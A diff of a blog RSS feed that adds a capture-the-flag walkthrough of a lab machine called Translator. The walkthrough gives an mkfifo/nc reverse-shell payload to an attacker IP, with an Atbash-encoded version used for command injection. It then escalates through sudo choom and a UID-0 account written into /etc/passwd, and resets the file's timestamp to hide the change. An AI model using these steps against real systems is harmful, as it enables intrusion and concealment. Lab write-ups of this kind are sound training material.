-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.13 -- -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.13:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.13:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[~] Starting Script(s)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[&amp;gt;] Running script &amp;#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&amp;#34; on ip 10.10.10.13
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h3 id=&#34;nmap&#34;&gt;Nmap&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;1000&lt;/span&gt; 10.10.10.13
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results-1&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   3072 08:cf:50:b2:4f:41:43:c4:66:56:ce:96:b9:04:8c:77 (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 40:b7:11:24:76:59:cd:e0:79:db:71:d1:39:29:d5:45 (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 44:64:ba:b8:52:4f:ca:00:dd:3e:c3:28:71:6f:77:76 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: nginx/1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two TCP ports are exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Translator machine.</description>
+      <content:encoded><![CDATA[<p><img alt="Translator VM" loading="lazy" src="/images/hmv/translator/vm.png"></p>
+<h2 id="target-information">Target Information</h2>
+<table>
+	<thead>
+			<tr>
+					<th>Role</th>
+					<th>IP Address</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Attacker</td>
+					<td><code>10.10.10.2</code></td>
+			</tr>
+			<tr>
+					<td>Machine</td>
+					<td><code>10.10.10.13</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.13 -- -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.10.10.13:22
+</span></span><span style="display:flex;"><span>Open 10.10.10.13:80
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[~] Starting Script(s)
+</span></span><span style="display:flex;"><span>[&gt;] Running script &#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&#34; on ip 10.10.10.13
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE REASON
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack
+</span></span></code></pre></div><hr>
+<h3 id="nmap">Nmap</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate<span style="color:#f92672">=</span><span style="color:#ae81ff">1000</span> 10.10.10.13
+</span></span></code></pre></div><h4 id="results-1">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   3072 08:cf:50:b2:4f:41:43:c4:66:56:ce:96:b9:04:8c:77 (RSA)
+</span></span><span style="display:flex;"><span>|   256 40:b7:11:24:76:59:cd:e0:79:db:71:d1:39:29:d5:45 (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 44:64:ba:b8:52:4f:ca:00:dd:3e:c3:28:71:6f:77:76 (ED25519)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html)
+</span></span><span style="display:flex;"><span>|_http-server-header: nginx/1.18.0
+</span></span></code></pre></div><p>Only two TCP ports are exposed:</p>
+<ul>
+<li><strong>22</strong> - OpenSSH</li>
+<li><strong>80</strong> - HTTP (nginx)</li>
+</ul>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-port-80">HTTP (Port 80)</h2>
+<p>Browsing to the web server reveals a simple page containing a text input field.</p>
+<p><img alt="HTTP Form" loading="lazy" src="/images/hmv/translator/http.png"></p>
+<p><img alt="Curl " loading="lazy" src="/images/hmv/translator/send_hello.png"></p>
+<p>When entering the string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hello
+</span></span></code></pre></div><p>the application returns:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>svool
+</span></span></code></pre></div><p><img alt="Cyber Chef" loading="lazy" src="/images/hmv/translator/cyber_chef.png"></p>
+<ul>
+<li><code>https://gchq.github.io/CyberChef/</code></li>
+</ul>
+<p>Initially I attempted to identify the encoding using CyberChef, but no automatic detection succeeded. After testing several classical ciphers, the output was identified as the <strong>Atbash cipher</strong>.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>Since the application appeared to process user input on the backend, I tested for command injection.</p>
+<p>Simple payloads did not produce visible output. However, the absence of output does not necessarily mean the application is not vulnerable, so I tested several reverse shell payloads.</p>
+<p>The standard Bash reverse shell failed, but the classic <strong>mkfifo + nc</strong> payload successfully established a reverse shell.</p>
+<p>Because the application translates the supplied input using the <strong>Atbash cipher</strong> before processing it, the payload must first be encoded with Atbash. The server then decodes it back to the original command and executes it.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/hmv/translator/rev_shell_web.png"></p>
+<h3 id="original-payload">Original Payload</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 10.10.10.2 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><h3 id="atbash-encoded-payload">Atbash-Encoded Payload</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>in /gnk/u;npurul /gnk/u;xzg /gnk/u|hs -r 2&gt;&amp;1|mx 10.10.10.2 <span style="color:#ae81ff">9001</span> &gt;/gnk/u
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After stabilizing the shell, I checked the current user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>A password was required, so I continued enumerating the web directory.</p>
+<p>Inside <code>/var/www/html</code> I discovered a strangely named file.</p>
+<p><img alt="Web Directory" loading="lazy" src="/images/hmv/translator/file_www.png"></p>
+<p>The filename was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hvxivg
+</span></span></code></pre></div><p>Its contents were:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Mb kzhhdliw rh zbfie3w4
+</span></span></code></pre></div><p>Because the web application itself uses the Atbash cipher, I decoded both the filename and the file contents.</p>
+<p>Filename:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hvxivg
+</span></span></code></pre></div><p>↓</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>secret
+</span></span></code></pre></div><p>Contents:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Mb kzhhdliw rh zbfie3w4
+</span></span></code></pre></div><p>↓</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>My password is ayurv3d4
+</span></span></code></pre></div><p><img alt="Decoded Filename" loading="lazy" src="/images/hmv/translator/file_name_dcode.png"></p>
+<p><img alt="Decoded Password" loading="lazy" src="/images/hmv/translator/pass_decode.png"></p>
+<ul>
+<li><code>https://www.dcode.fr/atbash-cipher</code></li>
+</ul>
+<hr>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>Since I already had a shell, enumerating local users was straightforward.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls /home
+</span></span></code></pre></div><p>or</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd
+</span></span></code></pre></div><p>The machine contained two users:</p>
+<ul>
+<li><code>india</code></li>
+<li><code>ocean</code></li>
+</ul>
+<p>Using the recovered password, only the <strong>ocean</strong> account authenticated successfully.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ocean : ayurv3d4
+</span></span></code></pre></div><p><img alt="Switch to ocean" loading="lazy" src="/images/hmv/translator/su_ocean.png"></p>
+<p><img alt="Users" loading="lazy" src="/images/hmv/translator/users.png"></p>
+<h3 id="ocean--india">ocean → india</h3>
+<p>Checking sudo permissions again revealed that <strong>ocean</strong> could execute <strong>choom</strong> as the <strong>india</strong> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo -l" loading="lazy" src="/images/hmv/translator/su_india.png"></p>
+<p>Reading both the man page and GTFOBins revealed that <code>choom</code> can execute arbitrary commands.</p>
+<p>Useful references:</p>
+<ul>
+<li><a href="https://gtfobins.org/gtfobins/choom/">https://gtfobins.org/gtfobins/choom/</a></li>
+<li><a href="https://man7.org/linux/man-pages/man1/choom.1.html">https://man7.org/linux/man-pages/man1/choom.1.html</a></li>
+</ul>
+<p>The following command spawns a Bash shell as <strong>india</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>choom -n <span style="color:#ae81ff">0</span> /bin/bash
+</span></span></code></pre></div><p>Where:</p>
+<ul>
+<li><code>-n</code> specifies the adjustment score.</li>
+<li><code>/bin/bash</code> is the command to execute.</li>
+</ul>
+<p><img alt="choom Man Page" loading="lazy" src="/images/hmv/translator/choom_man_page.png"></p>
+<p>After obtaining the shell, I switched to SSH for a more stable session.</p>
+<hr>
+<h3 id="india--root">india → root</h3>
+<p>Checking sudo permissions as <strong>india</strong> revealed the following binary could be executed as <strong>root</strong> without a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/bin/trans
+</span></span></code></pre></div><p>The binary is a translation utility capable of translating files using several translation engines.</p>
+<p>Reading its manual page showed that it accepts files as input and allows writing the translated output to another file.</p>
+<p><img alt="trans Man Page" loading="lazy" src="/images/hmv/translator/man_trans.png"></p>
+<p>My initial idea was to read <code>/root/.ssh/id_rsa</code>, but no private key existed.</p>
+<p><img alt="No Root SSH Key" loading="lazy" src="/images/hmv/translator/no_id_root.png"></p>
+<p>Instead, I targeted <code>/etc/passwd</code>.</p>
+<p>First, I created a backup of the file.</p>
+<p>The <code>trans</code> utility reformats text, repeats lines, and inserts additional whitespace, so having a backup proved useful during testing.</p>
+<p>I generated a password hash using OpenSSL.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>openssl passwd -6
+</span></span></code></pre></div><p>Then I created a modified copy of <code>/etc/passwd</code> containing a new user with UID <strong>0</strong> and GID <strong>0</strong>, effectively granting root privileges.</p>
+<p>After overwriting the original <code>/etc/passwd</code>, I logged in using the newly created account and obtained a root shell.</p>
+<p><img alt="Modified passwd" loading="lazy" src="/images/hmv/translator/passwd_trans.png"></p>
+<p><img alt="passwd Differences" loading="lazy" src="/images/hmv/translator/passwds_diff.png"></p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/translator/root_shell.png"></p>
+<hr>
+<h2 id="cleanup">Cleanup</h2>
+<p>After obtaining root access, I restored the original <code>/etc/passwd</code> from the backup created during exploitation.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cp /dev/shm/passwd.bak /etc/passwd
+</span></span></code></pre></div><p>Restoring the original file removes the temporary backdoor account and returns the system to its initial state.</p>
+<p><img alt="Clean passwd" loading="lazy" src="/images/hmv/translator/passwd_Clean.png"></p>
+<p>Since replacing <code>/etc/passwd</code> updates its timestamps, I restored the original modification time using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>touch -t <span style="color:#ae81ff">202205111435</span> /etc/passwd
+</span></span></code></pre></div><p>This resets the file&rsquo;s timestamp, making the restored file consistent with its original metadata.</p>
+<p><img alt="Restore Timestamp" loading="lazy" src="/images/hmv/translator/time_date_etc_passwd.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<h3 id="ssh">SSH</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ocean : ayurv3d4
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user flag : a6765hftgnhvugy473f
+</span></span><span style="display:flex;"><span>root flag : h87M5364V2343ubvgfy
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
